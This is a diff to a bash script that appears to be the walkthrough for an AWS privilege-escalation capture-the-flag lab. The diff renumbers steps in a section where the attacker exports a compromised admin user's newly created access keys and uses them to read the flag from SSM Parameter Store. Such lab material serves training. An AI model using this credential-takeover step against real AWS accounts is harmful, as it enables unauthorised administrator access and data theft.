@@ -246,15 +246,13 @@ if [[ ! $ADMIN_IDENTITY == *"$ADMIN_USER"* ]]; then
 fi
 echo -e "${GREEN}✓ Now using admin credentials${NC}\n"
 
-# [OBSERVATION] Step 9: Escalation is proven by the CTF flag capture step
-echo -e "${YELLOW}Step 9: Escalation proven by CTF flag capture${NC}"
 echo ""
 
-# [EXPLOIT] Step 10: Capture the CTF flag
+# [EXPLOIT] Step 9: Capture the CTF flag
 # The attacker now holds the admin user's fresh access keys (NEW_ACCESS_KEY / NEW_SECRET_KEY),
 # which carry AdministratorAccess. Use those credentials to read the scenario flag from
 # SSM Parameter Store — no additional credential-creation or assume-role step needed.
-echo -e "${YELLOW}Step 10: Capturing CTF flag from SSM Parameter Store${NC}"
+echo -e "${YELLOW}Step 9: Capturing CTF flag from SSM Parameter Store${NC}"
 unset AWS_SESSION_TOKEN
 export AWS_ACCESS_KEY_ID=$NEW_ACCESS_KEY
 export AWS_SECRET_ACCESS_KEY=$NEW_SECRET_KEY
